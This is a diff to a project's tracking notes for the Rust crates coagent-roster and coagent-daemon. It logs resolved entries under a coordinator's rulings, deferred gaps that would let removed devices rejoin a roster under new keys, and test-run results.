+- [x] Resolved (ROSTER-NOTES, 2026-12-11, the coordinator's ruling 5 (a)): the entry "`admit_view` repeats `admit`'s observer list instead of sharing it"
+  - Where: crates/coagent-roster/src/lib.rs `observer_may_not_send` (private), called by `admit` and `deputy::admit_view`; table test `tests/rn_observer_list.rs` (written from the base before the change)
+- [x] Resolved (ROSTER-NOTES, 2026-12-11, the coordinator's ruling 6 (a)): the entry "fork evidence about the deputy is kept per SESSION, first come" (check D-3)
+  - Where: crates/coagent-roster/src/deputy.rs `SessionChain::keep_evidence`: one pair per grant holder, at most `MAX_DEPUTY_EVIDENCE` (4) holders, first come, later pairs counted; tests `tests/rn_evidence.rs`; the two item18 tests now expect kept 1, unkept 4 and invariant (e) is per holder, under the coordinator's ruling
+- [x] Resolved (ROSTER-NOTES, 2026-12-11, the coordinator's ruling 8 (a)): the entry "`item13` builds, through `restamp`, a body that `settle` could not produce" (check N-4)
+  - Where: crates/coagent-roster/tests/rn_item13_starter.rs (keep-all refused `DuplicateKey`; keep-none records the drop and the member reports the key once, as the roster member); one comment line above `item13`, no assertion edited, under the coordinator's ruling
+- Note (ROSTER-NOTES, 2026-12-11; the coordinator's ruling 7, on the open entry "a kept entry could now carry its proposal record"): the entry stays open under the coordinator's ruling; three tests assert that a kept entry built by `settle` carries no proposal record: `crates/coagent-roster/tests/qa_settle_gate_rs/qa_settle_gate.rs:392` (check-owned), `tests/settle.rs:430`, `tests/deputy_admission.rs:1016`; building the record turns all three red, which needs a later ruling of the coordinator.
+- [ ] coagent-roster: a hostile deputy can admit a removed device under a new Noise key, and members accept it
+  - Where: crates/coagent-roster/src/deputy.rs admission rule 5 (key id only); the deputy's own intake refuses it only in an honest program
+  - Symptom: a deputy that ignores its intake signs an admission for a twin of a removed device; members' rule 5 compares key ids, so they accept it until the starter's next version settles it
+  - Why deferred: the coordinator's ruling 1 (c) keeps members' rules key id only (members hold different histories and must agree); a members' rule needs a signed record, option (b) of the ruling, a later round
+  - Discovered: 2026-12-11 during ROSTER-NOTES
+- [ ] coagent-roster: the starter's direct invitation can bring back a removed device's keys
+  - Where: the starter signs roster versions directly (`next_plain`, `add`); no check reads the record there
+  - Symptom: the starter invites a twin of a removed device (or the removed key id itself, I-6) and every member accepts the version
+  - Why deferred: the coordinator's ruling 2 (a): the starter's direct path stays open; any warning belongs on the starter's screen (not in this crate)
+  - Discovered: 2026-12-11 during ROSTER-NOTES
+- [ ] coagent-roster: keys the deputy's admissions held and the starter dropped can come back under a new Noise key
+  - Where: crates/coagent-roster/src/deputy.rs (the dropped-keys list holds key ids; rule 5 and the intakes compare key ids for dropped keys)
+  - Symptom: a dropped provisional device's signing key with a fresh Noise key is a new key id and is not refused as dropped
+  - Why deferred: the coordinator's ruling 3 (a): out of ROSTER-NOTES
+  - Discovered: 2026-12-11 during ROSTER-NOTES
+- [ ] coagent-daemon: the removed-keys record is empty after every restart of the starter's computer
+  - Where: crates/coagent-daemon/src/store.rs:264-265 (saves "The current signed roster" only) and crates/coagent-daemon/src/engine.rs:947 (a restart starts the chain from that one version)
+  - Symptom: once the daemon applies later roster versions and builds the intakes, every restart gives a chain started after any removal, whose record is empty, so the refusal of ROSTER-NOTES does not hold across it
+  - Why deferred: daemon work, under the coordinator's ruling 1 (c); the daemon would keep every roster version of a session and rebuild the chain from version 1
+  - Discovered: 2026-12-11 during ROSTER-NOTES
+- [ ] coagent-roster: `settle` and `next_keeping` do not check kept people against the removed-keys record
+  - Where: crates/coagent-roster/src/deputy.rs `settle` (from :319) and `next_keeping`
+  - Symptom: an honest deputy whose chain began after a removal (its record is empty) admits a twin of the removed device; members accept it (rule 5 is key id only) and the starter's `settle` keeps it by default
+  - Why deferred: not in the work items of ROSTER-NOTES under the coordinator's ruling; a check there changes what `settle` returns, a choice for a later ruling of the coordinator
+  - Discovered: 2026-12-11 during ROSTER-NOTES
+- Note (ROSTER-NOTES, 2026-12-12; the coordinator's ruling 9, on the open entry "ROSTER-SETTLE: items the independent check listed as NOT TESTED"): what this lane ran, at its own head and not as an independent party: the release property at the three committed seeds (`0xD3B07E5EED000001`, `0x0BADC0DE20261120`, `0x5EED0000DE9A0003`; 1,024 cases x 40 steps), exit 0 at each, every reach class of the base present with the same count at each of the three, and one class added ("evidence: a second holder forks after a first holder's pairs", 12 / 10 / 10). The entry stays open under the coordinator's ruling: the independent repeat of (3) and the one-by-one re-check of (4) (with the rows this lane adds or whose guard it edits) are left to the next independent check, and the coordinator closes the entry after it.
+- [ ] coagent-roster: the item18 test names say "every deputy compartment full" while the evidence compartment holds one holder's pair
+  - Where: crates/coagent-roster/tests/deputy_intake.rs `item18_a_roster_version_and_the_starters_intake_work_with_every_deputy_compartment_full` and `item18_with_every_deputy_compartment_full_the_starters_intake_works_with_the_grant_standing`; scripts/red-controls-roster.sh rows `D5.1-18`
+  - Symptom: the per-holder evidence bound (ROSTER-NOTES, the coordinator's ruling 6) left row `admissions_share_roster_store` not red on item18 (250 versions + 2 admissions + 1 kept pair = 253, below 256; measured in the first whole run of the red script at `4d28f76`); by the coordinator's ruling the red is unchanged and item18 builds 253 member versions (2..=254), so the stored total again reaches 256; the evidence compartment of both tests holds one holder's pair of four holders' room, which the names do not say
+  - Why deferred: the names are kept because two red rows name the first test, by the coordinator's ruling
+  - Discovered: 2026-12-12 during ROSTER-NOTES
